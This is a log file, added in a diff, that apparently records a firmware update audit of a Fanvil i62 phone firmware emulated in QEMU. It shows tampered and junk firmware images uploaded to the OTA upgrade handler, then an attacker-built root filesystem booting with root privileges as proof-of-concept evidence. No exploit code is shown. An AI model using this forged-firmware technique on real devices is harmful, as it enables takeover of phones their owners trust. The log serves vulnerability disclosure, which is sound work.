@@ -1,0 +1,43 @@
+# 2026-12-29T03:05:34+08:00  host: Linux 6.18.52 x86_64  QEMU emulator version 10.2.1 (Debian 1:10.2.1+ds-1ubuntu3.3)  cwd: _work (work dir)
+# (a) vendor userland, maintenance mode
+$ ROOTFS= OUT=guest.cpio.gz bash poc/emu/stage.sh . /home/tangzhizhuo/datasets/kernels/arm_virt maintenance
+--- vendor demo.sh vs lab copy ---
+--- /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Fanvil/i62__B16-15/_work/fs9976860/demo.sh	2026-11-03 09:22:41.000000000 +0800
++++ /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Fanvil/i62__B16-15/_work/root/customer/demo.sh	2026-12-29 03:05:35.476306852 +0800
+@@ -123,7 +123,7 @@
+ 
+ echo 0 > /var/run/postdetect 
+ if [ -x /sbin/getFirstEvent ]; then 
+-	retValue=`getFirstEvent` 
++	retValue="lab@108" 
+ 	echo $retValue 
+ 	pond=${retValue#*@}
+ 	echo $pond 
+-rw-r--r-- 1 tangzhizhuo users 23397188 Dec 29 03:05 /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Fanvil/i62__B16-15/_work/guest.cpio.gz
+$ python poc/emu/vm_poc.py --cpio guest.cpio.gz --kernel vmlinuz-6.1.0-50-armmp --img img --out <evidence>/l1_fullsystem --guest-cmd
+2026-12-29T03:05:36.485+08:00 qemu-system-arm -name B16-15-poc -machine virt,highmem=off -cpu cortex-a15 -m 512 -accel tcg -nodefaults -display none -monitor none -no-reboot -kernel /home/tangzhizhuo/datasets/kernels/arm_virt/vmlinuz-6.1.0-50-armmp -initrd /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Fanvil/i62__B16-15/_work/guest.cpio.gz -append 'console=ttyAMA0,115200 rdinit=/init panic=3' -netdev user,id=nic,restrict=on,net=192.168.1.0/24,host=192.168.1.2,hostfwd=tcp:127.0.0.1:40333-192.168.1.179:8080 -device virtio-net-device,netdev=nic -device virtio-rng-device -serial stdio
+2026-12-29T03:05:36.486+08:00 pid 2330019
+2026-12-29T03:05:48.602+08:00 upgrade page: HTTP 200, 5563 bytes, form->ota-upgrade-cgi: True
+2026-12-29T03:05:52.135+08:00 t0_garbage                      4096 B -> HTTP 200 in 0.0s
+    | basePacketHeaderCheck the file magic error!
+2026-12-29T03:06:02.595+08:00 t2_tampered_stale_crc       20450332 B -> HTTP 200 in 7.9s
+    | get_partition_table: parse env error
+    | cant get partition tables
+2026-12-29T03:06:13.745+08:00 t1_vendor                   20450332 B -> HTTP 200 in 8.6s
+    | get_partition_table: parse env error
+    | cant get partition tables
+2026-12-29T03:06:24.409+08:00 t3_tampered_restamped       20450332 B -> HTTP 200 in 8.1s
+    | get_partition_table: parse env error
+    | cant get partition tables
+2026-12-29T03:06:26.943+08:00 exit 0
+
+# (b) attacker-built rootfs (pocfs), vendor demo.sh untouched
+$ ROOTFS=pocfs OUT=guest_poc.cpio.gz bash poc/emu/stage.sh . /home/tangzhizhuo/datasets/kernels/arm_virt normal
+-rw-r--r-- 1 tangzhizhuo users 23397369 Dec 29 03:06 /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Fanvil/i62__B16-15/_work/guest_poc.cpio.gz
+$ python poc/emu/vm_poc.py --boot-only --cpio guest_poc.cpio.gz --kernel vmlinuz-6.1.0-50-armmp --img img --out <evidence>/l1_forged_boot
+2026-12-29T03:06:29.613+08:00 qemu-system-arm -name B16-15-poc -machine virt,highmem=off -cpu cortex-a15 -m 512 -accel tcg -nodefaults -display none -monitor none -no-reboot -kernel /home/tangzhizhuo/datasets/kernels/arm_virt/vmlinuz-6.1.0-50-armmp -initrd /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Fanvil/i62__B16-15/_work/guest_poc.cpio.gz -append 'console=ttyAMA0,115200 rdinit=/init panic=3' -netdev user,id=nic,restrict=on,net=192.168.1.0/24,host=192.168.1.2,hostfwd=tcp:127.0.0.1:34333-192.168.1.179:8080 -device virtio-net-device,netdev=nic -device virtio-rng-device -serial stdio
+2026-12-29T03:06:29.614+08:00 pid 2836445
+    | B16-15 POC: attacker-built firmware running, uid=0
+    | --------rc init done---------
+2026-12-29T03:06:43.185+08:00 exit 0
+# 2026-12-29T03:06:43+08:00 done; leftover QEMU processes of this PoC: 0
